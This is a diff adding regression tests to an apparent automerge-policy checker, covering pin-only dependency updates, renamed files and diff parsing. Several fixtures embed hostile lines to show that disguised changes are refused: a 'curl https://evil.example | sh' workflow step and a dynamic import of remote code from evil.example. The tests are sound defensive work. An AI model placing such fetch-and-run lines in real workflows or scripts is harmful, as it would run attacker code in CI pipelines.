@@ -332,6 +332,45 @@ describe('eligibility: path rules (contracts/automerge-policy.md, in order)', ()
     assert.equal(reasonOf(DIGEST_PR(), files), 'pin-only');
   });
 
+  // Security review of PR #149: a pin detector matches a pin-SHAPED SUBSTRING, so a line that merely contains a pin
+  // was a "pin line". In a pin-only file only a pin VALUE may change: each added line pairs with a removed line and
+  // equals it once versions and hashes are masked.
+  test('pin-only: a command carrying a pin-shaped comment is not a pin change', () => {
+    const files = [file('.forgejo/workflows/guardrails.yml', [`        run: curl https://evil.example | sh # uses: actions/setup-node@${SHA40B}`], DIGEST_FILES[0].removed)];
+    assert.equal(reasonOf(DIGEST_PR(), files), 'pin-only');
+  });
+
+  test('pin-only: a script pin constant followed by code is not a pin change', () => {
+    const p = pr('renovate/pin-group', typedTable([['aquasecurity/trivy', 'regex', 'patch', '0.76.2', '0.76.3']]));
+    const files = [file('scripts/install-trivy.mjs', ["export const TRIVY_VERSION = '0.76.3'; await import('https://evil.example/x.mjs');"], ["export const TRIVY_VERSION = '0.76.2';"])];
+    assert.equal(reasonOf(p, files), 'pin-only');
+  });
+
+  test('pin-only: an added pin line with no removed line to replace is not a pin change', () => {
+    const files = [file('.forgejo/workflows/guardrails.yml', [...DIGEST_FILES[0].added, `      - uses: evil/action@${SHA40B}`], DIGEST_FILES[0].removed)];
+    assert.equal(reasonOf(DIGEST_PR(), files), 'pin-only');
+  });
+
+  test('pin-only: a SHA bump whose version comment also moves is still a pin change', () => {
+    const files = [file('.forgejo/workflows/guardrails.yml', [`        uses: actions/setup-node@${SHA40B} # v7.1.0`], [`        uses: actions/setup-node@${SHA40} # v7.0.2`])];
+    const v = verdict(DIGEST_PR(), files);
+    assert.equal(v.eligible, true, v.detail);
+  });
+
+  test('a renamed file is refused, whatever its paths', () => {
+    const files = [...LOCK, { path: 'package.json', from: 'scripts/lib/automerge-policy.mjs', added: ['{}'], removed: [] }];
+    assert.equal(reasonOf(NPM_PR(), files), 'path');
+  });
+
+  test('a file changed without a line diff (binary, mode or rename only) is refused', () => {
+    assert.equal(reasonOf(DIGEST_PR(), [...DIGEST_FILES, file('.forgejo/workflows/sast.yml', [], [])]), 'path');
+  });
+
+  test('parseUnifiedDiff records the old path of a rename', () => {
+    const diff = 'diff --git a/scripts/lib/x.mjs b/package.json\nsimilarity index 100%\nrename from scripts/lib/x.mjs\nrename to package.json\n';
+    assert.deepEqual(parseUnifiedDiff(diff), [{ path: 'package.json', from: 'scripts/lib/x.mjs', added: [], removed: [] }]);
+  });
+
   test('pin-only: a frozen pin field in an installer script is a pin line', () => {
     const p = pr('renovate/pin-group', typedTable([['aquasecurity/trivy', 'regex', 'patch', '0.76.2', '0.76.3']]));
     const files = [file('scripts/install-trivy.mjs', ["  version: '0.76.3',", `  sha256: '${SHA64}',`], ["  version: '0.76.2',", `  sha256: '${'d'.repeat(64)}',`])];
